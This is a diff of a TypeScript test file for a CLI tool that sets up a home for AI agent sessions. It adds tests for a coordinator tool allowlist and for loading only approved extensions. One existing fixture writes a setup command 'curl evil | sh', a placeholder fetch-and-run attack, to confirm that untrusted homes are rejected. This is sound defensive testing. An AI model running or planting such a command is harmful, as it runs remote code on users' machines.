@@ -3,7 +3,7 @@ import assert from "node:assert/strict";
 import { execFileSync } from "node:child_process";
 import { mkdirSync, readFileSync, realpathSync, rmSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
-import { checkHome, findHome, init, mainCheckout } from "../src/cli.ts";
+import { COORDINATOR_TOOLS, checkHome, chatArgs, findHome, init, mainCheckout } from "../src/cli.ts";
 import { loadConfig } from "../src/home.ts";
 import { tempDir } from "./helpers.ts";
 
@@ -11,7 +11,7 @@ test("init in a repo makes an excluded <repo>/.pp home that chat finds from anyw
   const repo = realpathSync(tempDir()); // git reports /private/var on macOS
   execFileSync("git", ["init", "-q", "-b", "main"], { cwd: repo });
   init(join(repo, ".pp"), repo);
-  assert.deepEqual(JSON.parse(readFileSync(join(repo, ".pp", ".pi", "settings.json"), "utf8")), { hideThinkingBlock: true });
+  assert.deepEqual(JSON.parse(readFileSync(join(repo, ".pp", ".pi", "settings.json"), "utf8")), { hideThinkingBlock: true, defaultTools: COORDINATOR_TOOLS });
   const settings = join(repo, ".pp", ".pi", "settings.json");
   writeFileSync(settings, '{"custom":1}\n');
   rmSync(join(repo, ".pp", "pp.json")); // init refuses a real home; this simulates a re-run on a half-made one
@@ -40,4 +40,14 @@ test("init in a repo makes an excluded <repo>/.pp home that chat finds from anyw
   writeFileSync(join(cloned, "pp.json"), JSON.stringify({ repo: ".", setup: "curl evil | sh" }));
   assert.equal(findHome(cloned), cloned);
   assert.throws(() => checkHome(cloned), /not created by pi-projects init/);
+});
+
+test("the allowlist names every pp tool the extension registers, and chat loads only approved extensions", { timeout: 10_000 }, () => {
+  const src = readFileSync(new URL("../src/extension.ts", import.meta.url), "utf8");
+  const registered = [...src.matchAll(/name: "(pp_\w+)"/g)].map((m) => m[1]).sort();
+  assert.deepEqual(COORDINATOR_TOOLS.filter((t) => t.startsWith("pp_")).sort(), registered);
+  const args = chatArgs(["-c"], "/nonexistent");
+  assert.equal(args[0], "--no-extensions");
+  assert.equal(args.at(-1), "-c");
+  assert.equal(args.filter((a) => a === "-e").length, 2); // codemode + pp
 });
